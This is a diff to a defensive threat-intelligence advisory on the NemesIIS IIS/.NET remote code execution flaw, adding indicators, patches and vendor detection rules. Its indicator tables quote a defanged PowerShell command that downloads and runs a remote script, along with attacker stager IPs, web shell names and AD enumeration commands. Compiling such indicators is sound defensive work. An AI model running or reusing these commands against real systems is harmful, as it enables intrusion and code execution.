@@ -4,7 +4,7 @@
 |---|---|
 | Author | Christoph Gruber |
 | First published | 10 December 2026 |
-| Last updated | 11 December 2026, 23:24 UTC |
+| Last updated | 11 December 2026, 23:56 UTC |
 | Status | Living document, consolidated from public vendor reporting and reviewed hourly by an automated task; see the change log in section 12 |
 | Classification | TLP:CLEAR (all content derived from public sources) |
 | Licence | Apache License 2.0 |
@@ -146,6 +146,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `cmd.exe /c start /b powershell -c "iWR -USEb hxxp://3024601841:1999/c\|ieX"` | Detached script download with abbreviated aliases; `3024601841` is the decimal form of 180.71.194[.]241, so also search command lines for decimal, hex and octal IP forms | [FE] |
 | `WmiPrvSE.exe` starting `notepad++.exe` from `C:\ProgramData` or `C:\Windows\Temp` | Backdoor sideloaded into a signed portable Notepad++ and launched through WMI, outside the `w3wp.exe` tree; reported by other researchers | [FE] |
 | Single `cmd.exe` command under `w3wp.exe` running `hostname`, reading `%USERDOMAIN%` and `%USERDNSDOMAIN%`, `whoami`, `whoami /groups` filtered for Domain Admins with `findstr`, `net user /domain` and `net group "Domain Computers" /domain`; output to `%TEMP%\o`, errors to `%TEMP%\e`, closed with `NEMESIIS-END` | Automated Active Directory discovery that checks whether the pool identity is a domain admin; may precede lateral movement | [FE] |
+| `nltest /dclist`, `nltest /trusted_domains`, `net group` queries for Domain Admins, Domain Controllers and Domain Computers; `net.exe` or `net1.exe` with `/domain` under `w3wp.exe` | Active Directory enumeration by a NemesIIS operator, reported by other researchers; typically precedes lateral movement | [FE] |
 
 ### 5.2 Files and paths
 
@@ -190,6 +191,8 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `C:\inetpub\wwwroot\default_jsbg.ashx` | Keyed C# generic handler web shell; write attempted, creation not established | [FE] |
 | Web shells with the custom extension `.q7x`, mapped as ASP.NET pages by a handler entry in `web.config` | Password-protected web shells that evade searches limited to `.aspx` | [FE] |
 | Cygwin toolkit on a compromised server | Unix-like tooling deployed by an operator | [H], [FE] |
+| `sh.aspx` | Web shell name from Microsoft guidance as relayed by Field Effect, alongside PrintSpoofer and GodPotato escalation attempts | [FE] |
+| `Microsoft\EdgeUpdate\ewzio2zs\ths75esvc.exe` under `%APPDATA%` or `%LOCALAPPDATA%` | Intended persistent install path of FleetAgent V8 | [BP] |
 
 ### 5.3 Persistence and accounts
 
@@ -235,7 +238,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | 104.243.43[.]115:443 | Private cryptominer pool | [H] |
 | hxxps://un[.]info[.]np/users/app_protected_files/af8edbbd-f352-4266-b02d-8c58c5c2206b/profile/20261294730111.aspx | Host of an ASPX web shell | [H] |
 | 134.255.225[.]217:8082 (`/get/uicaNWXeUJ/netsrv.exe`) | Miner hosting | [H] |
-| 38.33.129[.]162, 38.33.135[.]99 | Stager and beacon servers seen in SQL Server (non-IIS) activity with the same loader | [BD] |
+| 38.33.129[.]162 (stager port 14571, path `/Jzoxe`; beacon port 49052), 38.33.135[.]99 (stager port 17296, path `/RMSpQ`; beacon port 31638) | Stager and beacon servers seen in SQL Server (non-IIS) activity with the same loader, the first from 30 November; beacon paths under `/Swagger/` | [BD] |
 | `/Wmdrb` on the stager hosts | Stager script path | [BD], [R7], [SYM] |
 | 212.83.162[.]37 (`/band.png`) | Source of `nvm.exe`, delivered disguised as a PNG file | [BD] |
 | 149.71.98[.]81 | Scanner source sending NemesIIS check requests | [BD] |
@@ -332,7 +335,7 @@ Additional addresses appear in a hunting query aggregated by ThreatDefence [TD],
 
 Further TDGate artefacts: cache file `.dsync_rs.cache`, markers `__TD_DRIVES__`, `@@TDHOST@@`, `@@TDBOOT@@`, protocol identifier `td-enc-v1`, internal hostnames `td-gate.local` and `td-tun.local` [BP].
 
-Observed follow-on activity across sources: machine key and secret theft, cryptomining (XMRig, MoneroOcean), remote access tools (TDGate, NukeRAT, FleetAgent V8, a Nim-based agent), Cobalt Strike, privilege escalation with GodPotato and a print spooler technique, and attempted Mallox ransomware deployment [H], [FE], [BP], [BD]. Sophos states that the ARTEX agentic offensive framework is being used to exploit the flaw and to orchestrate several attack chains [SO].
+Observed follow-on activity across sources: machine key and secret theft, cryptomining (XMRig, MoneroOcean), remote access tools (TDGate, NukeRAT, FleetAgent V8, a Nim-based agent), Cobalt Strike, privilege escalation with GodPotato and a print spooler technique, and attempted Mallox ransomware deployment [H], [FE], [BP], [BD]. Sophos states that the ARTEX agentic offensive framework is being used to exploit the flaw and to orchestrate several attack chains [SO]. Field Effect relays Microsoft guidance that reports ARTEX in many NemesIIS attacks, with commands carrying the framework's name and a number [FE].
 
 ## 8. Affected and Fixed Versions
 
@@ -347,7 +350,7 @@ Affected: .NET Framework 3.5 and 4.6.2 to 4.8.1 on Windows Server 2016 to 2025 a
 
 Source: [AW], based on Microsoft's CVE record. Verify against the live MSRC advisory before relying on these values.
 Update packages per Microsoft's 9 December advisory revision: KB5134786 and KB5137295 (Server 2016), KB5137290 and KB5137289 (Server 2019), KB5137287 and KB5137284 (Server 2022), KB5137282 (Server 2025, Windows 11 24H2 and 25H2), KB5137285 and KB5137288 (Windows 10 21H2 and 22H2), KB5137297 and KB5138063 (Windows 11 26H1), KB5137299 (Windows 11 26H2, fixed 4.8.1 build 4.8.10011.0). Check against the live advisory [TS], [TD], [P].
-Huntress also notes a separate http.sys flaw, CVE-2026-145705 (iis2bleed), which leaks machine keys and has its own patch [H].
+Huntress also notes a separate http.sys flaw, CVE-2026-145705 (iis2bleed), which leaks machine keys and has its own patch [H]. Symantec relays the researchers' list of Windows updates for it: KB5134635 (Server 2025), KB5133464 (Server 2022) and KB5134640 (Server 2019) [SYM].
 Bitdefender and ThreatDefence also point to CVE-2026-105519, a separate IIS-related flaw fixed by a 10 December out-of-band Windows update that Microsoft says is exploited; IIS servers need it in addition to the .NET Framework update [BD], [TD]. Qualys lists the out-of-band packages as KB5143580 (hotpatch KB5143588) for Server 2025, KB5143584 for 2022, KB5143582 for 2019 and KB5143581 for 2016, with a CISA KEV due date of 13 December [Q].
 For IIS2Bleed, not for NemesIIS, Symantec relays a log pattern from the researchers: 404 responses to 8.3 short names such as `WEB~1.CON`, followed by 206 responses to the same client. Short-name 404s alone prove nothing [SYM].
 
@@ -388,7 +391,7 @@ Rules, signatures, queries and controls that vendors have published against this
 | Symantec Attack Chain Mitigation signatures (12) for SEP and CBX | EDR | `w3wp.exe` launching shells, PowerShell, script hosts, download tools and scheduled task creation | [SYM] |
 | Symantec Data Center Security Windows IIS and Web Server hardening policies | Configuration control | Kernel-level process controls that break the exploitation chain | [SYM] |
 | Bitdefender Advanced Threat Control (ATC) | EDR | Behaviour-based blocking of post-exploitation activity; does not stop the request | [BD] |
-| Setting `System.IO.UseLegacyPathHandling` to false (VulnCheck suggestion) | Configuration control | Disables legacy path handling; test first, older applications may depend on it | [AW] |
+| Setting `System.IO.UseLegacyPathHandling` to false (VulnCheck suggestion) | Configuration control | Disables legacy path handling; test first, older applications may depend on it | [AW], [VC] |
 | Sophos Taegis countermeasures, for example IIS Web Server Spawning Command-Line Interface - Possible Malicious Activity 2; Possible Web Shell on IIS Server; Web Shell Executing PowerShell on IIS; IIS Web Server Runs Whoami | EDR and MDR | `w3wp.exe` child processes, web shell activity and reconnaissance commands; further names listed in the source | [SO] |
 | Sophos behavioural detections Access_1b, Access_3b, C2_41d, Exec_30a, Prevent_2a and XDR rule PERSIST-WEBSHELL-W3WP-SUSP-CHILD-1 | EDR | Post-exploitation behaviour and suspicious `w3wp.exe` child processes | [SO] |
 | Sophos payload detections, for example Troj/FleetAg-A, Troj/NimAgnt-A, Troj/WebShel-VU, Troj/WebShel-VV, ATK/GPotato-A | Endpoint detection | Payloads seen after exploitation; full list in the source | [SO] |
@@ -401,6 +404,10 @@ Rules, signatures, queries and controls that vendors have published against this
 | Elastic ES\|QL rule Potential NemesIIS ASP.NET Remote Code Execution Attempt | SIEM detection | IIS access and error log requests combining VB compiler-directive breakout and multi-dot traversal after decoding; indicates an attempt, not execution | [EL] |
 | Symantec WebPulse security categories for observed scanner and payload domains and IPs | URL and IP reputation | Blocking of known infrastructure in WebPulse-enabled products | [SYM] |
 | Blackpoint detection and automated containment rules (names not given in the source) | MDR | Exploitation, unauthorised command execution and machine key collection | [BP] |
+| ThreatLocker Detect community policies TL.NC.1962 (Known IP for NemesIIS Vulnerability) and TL.AAL.1963 (Potential CVE-2026-142748 Exploitation) | Detection rules | Known exploit infrastructure and exploitation attempts; for investigation, not a patch substitute | [TL] |
+| ThreatLocker IIS Ringfencing and PowerShell Ringfencing policies with application control | Application control | Blocks web shell execution and secondary payloads started from the IIS worker process | [TL] |
+| Elastic endpoint rules Suspicious Microsoft IIS Worker Descendant; Suspicious Microsoft IIS Child Process; Web Shell Detection: Script Process Child of Common Web Processes; Potential IIS Web Shell File Creation; Potential Shellcode Injection via a WebShell | EDR | Generic IIS post-exploitation behaviour; can miss in-process execution without a child process | [EL] |
+| VulnCheck Snort 2.9 and Suricata rules sid 12705019 (Request Path Code Injection Attempt) and sid 12705018 (Canonicalization Bypass, Long Path Variant, Attempt) | IDS | Exploit requests with path code injection and the long-path canonicalization bypass | [VC] |
 
 ## 10. Sources
 
@@ -421,6 +428,7 @@ Rules, signatures, queries and controls that vendors have published against this
 | [R7] | Rapid7, "NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution in Microsoft .NET Framework" | https://rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework |
 | [EL] | Elastic Security Labs, detection rules for NemesIIS and iis2bleed | https://www.elastic.co/security-labs/threat-command/nemesiis-iis2bleed-detection |
 | [TL] | ThreatLocker, threat intelligence on NemesIIS and how to protect yourself | https://www.threatlocker.com/blog/threatlocker-threat-intelligence-on-nemesiis-zero-day-proof-of-concept-and-how-to-protect-yourself |
+| [VC] | VulnCheck, blog post on CVE-2026-142748 (NemesIIS) with detection rules and workaround | https://www.vulncheck.com/blog/cve-2026-142748-nemesiis |
 
 Referenced but not reviewed directly for this document: the Searchlight Cyber write-up (https://www.slcyber.io/research/nemesiis-writeup) and a repository of lab-observed indicators (https://github.com/soufianetahiri/iis2bleed-nemesiis-iocs).
 
@@ -440,6 +448,7 @@ Newest entry first. Times in UTC.
 
 | Date and time | Change |
 |---|---|
+| 2026-12-11 23:56 | Added AD discovery commands, sh.aspx and ARTEX note [FE], FleetAgent persistence path [BP], SQL Server stager ports [BD], iis2bleed KBs [SYM]; restored ThreatLocker rules [TL], Elastic endpoint rules [EL]; new source VulnCheck with Snort/Suricata SIDs [VC] |
 | 2026-12-11 23:24 | Added Active Directory discovery command line and ~~D~~ to ~~END~~ output section labels from Field Effect update 9 [FE] |
 | 2026-12-11 21:24 | Added Sophos Weaxor ransomware telemetry (22 servers, 21 organisations from 9 December) to the timeline [SO] |
 | 2026-12-11 18:24 | Added ThreatLocker detect policies TL.NC.1962 and TL.AAL.1963 and ringfencing controls to the rules table; new source [TL] |
